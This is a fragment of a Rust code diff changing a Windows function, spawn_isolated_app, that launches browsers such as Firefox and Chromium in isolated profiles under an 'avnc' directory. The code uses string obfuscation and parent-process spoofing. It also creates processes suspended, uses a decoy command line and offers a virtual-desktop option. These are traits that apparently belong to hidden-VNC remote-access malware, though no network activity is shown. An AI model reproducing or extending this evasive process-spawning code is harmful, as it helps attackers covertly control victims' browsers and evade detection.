         args.push(format!("--force-device-scale-factor={}", scale_factor));
-    } else if prog_lower.contains(obf_macro::obf!("firefox.exe").as_str()) {
-        let user_data = avnc_localappdata.join(obf_macro::obf!("Mozilla").as_str()).join(obf_macro::obf!("Firefox").as_str()).join(obf_macro::obf!("Profiles").as_str()).join(obf_macro::obf!("cumster").as_str());
-        let _ = std::fs::create_dir_all(&user_data);
-        
-        let user_js_path = user_data.join("user.js");
-        let prefs = format!(
-            "user_pref(\"layers.acceleration.disabled\", true);\n\
-             user_pref(\"gfx.direct2d.disabled\", true);\n\
-             user_pref(\"gfx.webrender.all\", false);\n\
-             user_pref(\"gfx.webrender.software\", true);\n\
-             user_pref(\"layout.css.devPixelsPerPx\", \"{}\");\n",
-            scale_factor
-        );
-
-        let _ = std::fs::write(user_js_path, prefs);
-
-        args.push(obf_macro::obf!("-no-remote").as_str().to_string());
-        args.push(obf_macro::obf!("-profile").as_str().to_string());
-        args.push(user_data.to_string_lossy().to_string());
     }
 
     for arg in &args {
@@ -509,11 +606,6 @@ pub fn spawn_isolated_app(
         full_cmdline.push_str(arg);
     }
 
-    let mut env_block = if is_chromium {
-        create_env_block(None, None)
-    } else {
-        create_env_block(Some(&avnc_appdata.to_string_lossy()), Some(&avnc_localappdata.to_string_lossy()))
-    };
     let mut cmdline_utf16: Vec<u16> = full_cmdline.encode_utf16().collect();
     cmdline_utf16.push(0);
     
@@ -524,7 +616,7 @@ pub fn spawn_isolated_app(
     let mut dummy_cmdline_utf16: Vec<u16> = dummy_cmdline.encode_utf16().collect();
     dummy_cmdline_utf16.push(0);
     
-    use windows::Win32::System::Threading::{CreateProcessW, PROCESS_INFORMATION, NORMAL_PRIORITY_CLASS, STARTF_USESHOWWINDOW, CREATE_UNICODE_ENVIRONMENT, InitializeProcThreadAttributeList, UpdateProcThreadAttribute, DeleteProcThreadAttributeList, CREATE_SUSPENDED};
+    use windows::Win32::System::Threading::{CreateProcessW, PROCESS_INFORMATION, NORMAL_PRIORITY_CLASS, STARTF_USESHOWWINDOW, InitializeProcThreadAttributeList, UpdateProcThreadAttribute, DeleteProcThreadAttributeList, CREATE_SUSPENDED};
     use windows::Win32::UI::WindowsAndMessaging::SW_SHOWNORMAL;
     use windows::Win32::System::Threading::{PROC_THREAD_ATTRIBUTE_PARENT_PROCESS, STARTUPINFOEXW};
     use windows::Win32::Foundation::BOOL;
@@ -573,7 +665,7 @@ pub fn spawn_isolated_app(
     let is_virtual_desktop = desktop_name.is_some();
     let mut attr_size = 0;
     let mut attr_list = Vec::new();
-    let mut process_flags = NORMAL_PRIORITY_CLASS | CREATE_UNICODE_ENVIRONMENT;
+    let mut process_flags = NORMAL_PRIORITY_CLASS;
     if !is_virtual_desktop {
         process_flags |= CREATE_SUSPENDED;
     }
@@ -619,7 +711,7 @@ pub fn spawn_isolated_app(
             None,
             BOOL(0),
             process_flags,
-            Some(env_block.as_mut_ptr() as *const _),
+            None,
             PCWSTR(current_dir_utf16.as_ptr()),
             &siex.StartupInfo,
             &mut pi,
@@ -641,11 +733,7 @@ pub fn spawn_isolated_app(
             file_utf16.push(0);
             
             let params_string = if is_virtual_desktop {
-                let mut p_args = Vec::new();
-                for a in args {
-                    p_args.push(a);
-                }
-                p_args.join(" ")
+                args.join(" ")
             } else {
                 String::new()
             };
@@ -803,8 +891,8 @@ pub fn spawn_isolated_app(
          }
      }
 
-     crate::debug_log::log_debug(&format!("spawn_isolated_app: Finished. dwProcessId={}, avnc_profile_dir={:?}", pi.dwProcessId, avnc_profile_dir));
-     Ok((pi.dwProcessId, pi.hProcess, avnc_profile_dir))
+     crate::debug_log::log_debug(&format!("spawn_isolated_app: Finished. dwProcessId={}", pi.dwProcessId));
+     Ok((pi.dwProcessId, pi.hProcess, backup))
 }
 
 #[cfg(windows)]
